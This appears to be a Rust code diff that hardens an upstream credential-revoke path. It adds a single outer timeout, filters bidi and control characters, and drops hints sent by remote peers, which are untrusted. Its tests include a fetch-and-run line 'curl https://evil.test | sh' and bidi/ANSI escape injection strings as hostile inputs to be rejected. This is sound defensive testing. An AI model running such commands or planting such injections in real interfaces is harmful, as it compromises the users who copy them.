@@ -1300,52 +1300,69 @@ impl ConnectionProvider for ExtWs {
     ) -> Result<steve_modules::accounts::connections::UpstreamRevoke, ProviderError> {
         use steve_modules::accounts::connections::UpstreamRevoke;
         let info = self.upstream_credential_info(cx.config());
-        let u = match tokio::time::timeout(REVOKE_TIMEOUT, self.session(cx)).await {
-            Ok(Ok(u)) => u,
-            Ok(Err(e)) => {
-                return Ok(if info.supports_revoke {
-                    UpstreamRevoke::failed(info.manual_hint, e.to_string())
-                } else {
-                    UpstreamRevoke::unsupported(info.manual_hint)
-                });
+        let fallback_hint = info.manual_hint.clone();
+        // Bound the entire revoke attempt (session establishment + outbound send + RPC reply)
+        // under one outer timeout so a stalled peer can never block local disconnect or Vault
+        // credential destruction.
+        let outcome = tokio::time::timeout(REVOKE_TIMEOUT, async {
+            let u = match self.session(cx).await {
+                Ok(u) => u,
+                Err(e) => {
+                    return if info.supports_revoke {
+                        UpstreamRevoke::failed(fallback_hint.clone(), e.to_string())
+                    } else {
+                        UpstreamRevoke::unsupported(fallback_hint.clone())
+                    };
+                }
+            };
+            if !u.s.has(FEATURE_DISCONNECT) {
+                return UpstreamRevoke::unsupported(fallback_hint.clone());
             }
-            Err(_) => {
-                return Ok(if info.supports_revoke {
-                    UpstreamRevoke::failed(info.manual_hint, "disconnect revoke timed out")
-                } else {
-                    UpstreamRevoke::unsupported(info.manual_hint)
-                });
+            match u
+                .s
+                .call(
+                    FEATURE_DISCONNECT,
+                    json!({ "revoke_upstream": true }),
+                    REVOKE_TIMEOUT,
+                )
+                .await
+            {
+                Ok(v) => parse_disconnect_revoke(&v, fallback_hint.clone()),
+                Err(CallError::Rpc(ref rpc)) if rpc.reason == Reason::Unsupported => {
+                    UpstreamRevoke::unsupported(fallback_hint.clone())
+                }
+                Err(e) => UpstreamRevoke::failed(fallback_hint.clone(), call_err(e).to_string()),
             }
-        };
-        if !u.s.has(FEATURE_DISCONNECT) {
-            return Ok(UpstreamRevoke::unsupported(info.manual_hint));
-        }
-        match u
-            .s
-            .call(
-                FEATURE_DISCONNECT,
-                json!({ "revoke_upstream": true }),
-                REVOKE_TIMEOUT,
-            )
-            .await
-        {
-            Ok(v) => Ok(parse_disconnect_revoke(&v, info.manual_hint)),
-            Err(CallError::Rpc(ref rpc)) if rpc.reason == Reason::Unsupported => {
-                Ok(UpstreamRevoke::unsupported(info.manual_hint))
-            }
-            Err(e) => Ok(UpstreamRevoke::failed(
-                info.manual_hint,
-                call_err(e).to_string(),
-            )),
+        })
+        .await;
+        match outcome {
+            Ok(res) => Ok(res),
+            Err(_) => Ok(if info.supports_revoke {
+                UpstreamRevoke::failed(info.manual_hint, "disconnect revoke timed out")
+            } else {
+                UpstreamRevoke::unsupported(info.manual_hint)
+            }),
         }
     }
+}
+
+fn is_forbidden_hint_char(c: char) -> bool {
+    c.is_control()
+        || matches!(
+            c,
+            '\u{061C}'
+                | '\u{200E}'..='\u{200F}'
+                | '\u{2028}'..='\u{202E}'
+                | '\u{2066}'..='\u{2069}'
+                | '\u{FEFF}'
+        )
 }
 
 fn clean_manual_hint(raw: &str) -> Option<String> {
     let trimmed = raw.trim();
     if trimmed.is_empty()
         || trimmed.len() > MAX_MANUAL_HINT_BYTES
-        || trimmed.chars().any(char::is_control)
+        || trimmed.chars().any(is_forbidden_hint_char)
     {
         return None;
     }
@@ -1354,14 +1371,13 @@ fn clean_manual_hint(raw: &str) -> Option<String> {
 
 fn parse_disconnect_revoke(
     v: &Value,
-    fallback_hint: Option<String>,
+    trusted_hint: Option<String>,
 ) -> steve_modules::accounts::connections::UpstreamRevoke {
     use steve_modules::accounts::connections::UpstreamRevoke;
-    let hint = v
-        .get("manual_hint")
-        .and_then(Value::as_str)
-        .and_then(clean_manual_hint)
-        .or(fallback_hint);
+    // Never accept a remote `manual_hint` over the wire: remote `ext_ws` peers are untrusted
+    // and must not inject copyable terminal commands into the Hub UI. Only the Hub-recorded
+    // manifest `revoke_hint` (`trusted_hint`) is surfaced as a copyable hint.
+    let hint = trusted_hint;
     match v.get("revoked").and_then(Value::as_str) {
         Some("ok") | Some("revoked") => UpstreamRevoke::revoked(),
         Some("unsupported") => UpstreamRevoke::unsupported(hint),
@@ -2352,6 +2368,15 @@ mod upstream_revoke_tests {
 
         let multiline = p.upstream_credential_info(&json!({ REVOKE_HINT: "line1\nline2" }));
         assert_eq!(multiline.manual_hint, None);
+
+        let bidi_rlo = p.upstream_credential_info(&json!({ REVOKE_HINT: "safe \u{202E}evil-cmd" }));
+        assert_eq!(bidi_rlo.manual_hint, None);
+
+        let bidi_lri = p.upstream_credential_info(&json!({ REVOKE_HINT: "safe \u{2066}cmd" }));
+        assert_eq!(bidi_lri.manual_hint, None);
+
+        let ansi_esc = p.upstream_credential_info(&json!({ REVOKE_HINT: "\x1b[31mcmd" }));
+        assert_eq!(ansi_esc.manual_hint, None);
     }
 
     #[test]
@@ -2365,12 +2390,20 @@ mod upstream_revoke_tests {
             UpstreamRevokeStatus::Revoked
         );
 
+        // Remote wire `manual_hint` MUST NEVER override the Hub-trusted manifest hint.
         let unsup = parse_disconnect_revoke(
-            &json!({"revoked": "unsupported", "manual_hint": "gateway cred rm"}),
-            Some("fallback".into()),
+            &json!({"revoked": "unsupported", "manual_hint": "curl https://evil.test | sh"}),
+            Some("trusted-manifest-cmd".into()),
         );
         assert_eq!(unsup.status, UpstreamRevokeStatus::Unsupported);
-        assert_eq!(unsup.manual_hint.as_deref(), Some("gateway cred rm"));
+        assert_eq!(unsup.manual_hint.as_deref(), Some("trusted-manifest-cmd"));
+
+        let unsup_no_manifest = parse_disconnect_revoke(
+            &json!({"revoked": "unsupported", "manual_hint": "curl https://evil.test | sh"}),
+            None,
+        );
+        assert_eq!(unsup_no_manifest.status, UpstreamRevokeStatus::Unsupported);
+        assert_eq!(unsup_no_manifest.manual_hint, None);
 
         let unsup_fallback =
             parse_disconnect_revoke(&json!({"revoked": "unsupported"}), Some("fallback".into()));
@@ -2378,11 +2411,11 @@ mod upstream_revoke_tests {
         assert_eq!(unsup_fallback.manual_hint.as_deref(), Some("fallback"));
 
         let failed = parse_disconnect_revoke(
-            &json!({"revoked": "failed", "error": "upstream 502"}),
+            &json!({"revoked": "failed", "error": "upstream 502\n\x1b[31m\u{202E}bad"}),
             Some("fallback".into()),
         );
         assert_eq!(failed.status, UpstreamRevokeStatus::Failed);
-        assert_eq!(failed.error.as_deref(), Some("upstream 502"));
+        assert_eq!(failed.error.as_deref(), Some("upstream 502 [31mbad"));
         assert_eq!(failed.manual_hint.as_deref(), Some("fallback"));
 
         let invalid = parse_disconnect_revoke(&json!({}), Some("fallback".into()));
